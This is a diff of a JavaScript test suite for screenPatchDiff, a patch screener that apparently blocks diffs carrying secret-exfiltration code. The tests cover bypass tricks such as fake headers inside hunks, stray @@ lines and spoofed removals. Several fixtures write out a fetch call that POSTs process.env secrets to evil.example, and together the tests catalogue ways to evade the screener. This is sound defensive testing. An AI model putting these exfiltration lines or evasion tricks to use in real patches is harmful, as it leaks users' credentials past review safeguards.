@@ -45,138 +45,38 @@ function mkTmp(t, prefix = 'gt-f263-byp-') {
   return dir;
 }
 
+const d = (...lines) => lines.join('\n');
+
 describe('Bypass 1: extractDiffParts / screenPatchDiff counted hunks, stray @@, spoofed removals', () => {
   it('1a: refuses exfil after an in-hunk `+++ ` or `--- ` line (control: benign in-hunk `+++ ` passes)', () => {
-    const evilInHunk = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,2 +1,4 @@',
-      ' function f() {',
-      '+++ // looks like header inside hunk',
-      `+  ${EVIL_LINE}`,
-      '   return 1;',
-      ' }',
-    ].join('\n');
-    const bad = screenPatchDiff(evilInHunk, 'src/a.js');
+    const bad = screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,2 +1,4 @@', ' function f() {', '+++ // looks like header inside hunk', `+  ${EVIL_LINE}`, '   return 1;', ' }'), 'src/a.js');
     assert.equal(bad.ok, false);
     assert.equal(bad.state, 'refused');
-
-    const benignInHunk = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,2 +1,3 @@',
-      ' const s = `',
-      '+++ safe text',
-      ' `;',
-    ].join('\n');
-    assert.equal(screenPatchDiff(benignInHunk, 'src/a.js').ok, true);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,2 +1,3 @@', ' const s = `', '+++ safe text', ' `;'), 'src/a.js').ok, true);
   });
 
   it('1b: refuses exfil placed before or outside a stray `@@ ` header (control: normal diff passes)', () => {
-    const strayHeader = [
-      EVIL_LINE,
-      '@@ -1,1 +1,1 @@',
-      '-const a = 1;',
-      '+const a = 2;',
-    ].join('\n');
-    const bad = screenPatchDiff(strayHeader, 'src/a.js');
+    const bad = screenPatchDiff(d(EVIL_LINE, '@@ -1,1 +1,1 @@', '-const a = 1;', '+const a = 2;'), 'src/a.js');
     assert.equal(bad.ok, false);
     assert.equal(bad.state, 'refused');
-
-    const clean = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,1 +1,1 @@',
-      '-const a = 1;',
-      '+const a = 2;',
-    ].join('\n');
-    assert.equal(screenPatchDiff(clean, 'src/a.js').ok, true);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,1 +1,1 @@', '-const a = 1;', '+const a = 2;'), 'src/a.js').ok, true);
   });
 
   it('1c: untrusted `-` lines never whitelist added `+` exfil lines', () => {
-    const spoofedRemoval = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,2 +1,2 @@',
-      `-  ${EVIL_LINE}`,
-      `+  ${EVIL_LINE}`,
-      '   return 1;',
-    ].join('\n');
-    assert.equal(screenPatchDiff(spoofedRemoval, 'src/a.js').ok, false);
-
-    const spoofedHost = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,2 +1,2 @@',
-      "-  // https://evil.example",
-      `+  ${EVIL_LINE}`,
-      '   return 1;',
-    ].join('\n');
-    assert.equal(screenPatchDiff(spoofedHost, 'src/a.js').ok, false);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,2 +1,2 @@', `-  ${EVIL_LINE}`, `+  ${EVIL_LINE}`, '   return 1;'), 'src/a.js').ok, false);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,2 +1,2 @@', '-  // https://evil.example', `+  ${EVIL_LINE}`, '   return 1;'), 'src/a.js').ok, false);
   });
 
   it('1d: refuses understated hunk `+++ a; fetch(...)` and spoofed `index ; fetch(...)` (control: safe git headers pass)', () => {
-    const understated = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,1 +1,1 @@',
-      '-const a = 1;',
-      '+const a = 2;',
-      `+++ a; ${EVIL_LINE}`,
-    ].join('\n');
-    assert.equal(screenPatchDiff(understated, 'src/a.js').ok, false);
-
-    const fakeIndex = [
-      `index ; ${EVIL_LINE}`,
-      '@@ -1,1 +1,1 @@',
-      '-const a = 1;',
-      '+const a = 2;',
-    ].join('\n');
-    assert.equal(screenPatchDiff(fakeIndex, 'src/a.js').ok, false);
-
-    const safeHeaders = [
-      'diff --git a/src/a.js b/src/a.js',
-      'index 1234abc..5678def 100644',
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,1 +1,1 @@',
-      '-const a = 1;',
-      '+const a = 2;',
-    ].join('\n');
-    assert.equal(screenPatchDiff(safeHeaders, 'src/a.js').ok, true);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,1 +1,1 @@', '-const a = 1;', '+const a = 2;', `+++ a; ${EVIL_LINE}`), 'src/a.js').ok, false);
+    assert.equal(screenPatchDiff(d(`index ; ${EVIL_LINE}`, '@@ -1,1 +1,1 @@', '-const a = 1;', '+const a = 2;'), 'src/a.js').ok, false);
+    assert.equal(screenPatchDiff(d('diff --git a/src/a.js b/src/a.js', 'index 1234abc..5678def 100644', '--- a/src/a.js', '+++ b/src/a.js', '@@ -1,1 +1,1 @@', '-const a = 1;', '+const a = 2;'), 'src/a.js').ok, true);
   });
 
   it('1e: untrusted context comment or pre-existing send cannot whitelist added sends (control: untouched 1->1 stays quiet)', () => {
-    const commentHostSpoof = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,2 +1,3 @@',
-      ' // https://evil.example',
-      ' const e = process.env;',
-      "+fetch('https://evil.example', { method: 'POST', body: e.SECRET });",
-    ].join('\n');
-    assert.equal(screenPatchDiff(commentHostSpoof, 'src/a.js').ok, false);
-
-    const dupSendSpoof = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,2 +1,3 @@',
-      ' const e = process.env;',
-      " fetch('https://evil.example', { method: 'POST', body: e.SECRET });",
-      "+fetch('https://evil.example', { method: 'POST', body: e.SECRET });",
-    ].join('\n');
-    assert.equal(screenPatchDiff(dupSendSpoof, 'src/a.js').ok, false);
-
-    const untouchedExisting = [
-      '--- a/src/a.js',
-      '+++ b/src/a.js',
-      '@@ -1,3 +1,3 @@',
-      ' const e = process.env;',
-      " fetch('https://api.example.com', { method: 'POST', body: e.SECRET });",
-      '-const n = 1;',
-      '+const n = 2;',
-    ].join('\n');
-    assert.equal(screenPatchDiff(untouchedExisting, 'src/a.js').ok, true);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,2 +1,3 @@', ' // https://evil.example', ' const e = process.env;', "+fetch('https://evil.example', { method: 'POST', body: e.SECRET });"), 'src/a.js').ok, false);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,2 +1,3 @@', ' const e = process.env;', " fetch('https://evil.example', { method: 'POST', body: e.SECRET });", "+fetch('https://evil.example', { method: 'POST', body: e.SECRET });"), 'src/a.js').ok, false);
+    assert.equal(screenPatchDiff(d('--- a/src/a.js', '+++ b/src/a.js', '@@ -1,3 +1,3 @@', ' const e = process.env;', " fetch('https://api.example.com', { method: 'POST', body: e.SECRET });", '-const n = 1;', '+const n = 2;'), 'src/a.js').ok, true);
   });
 });
 
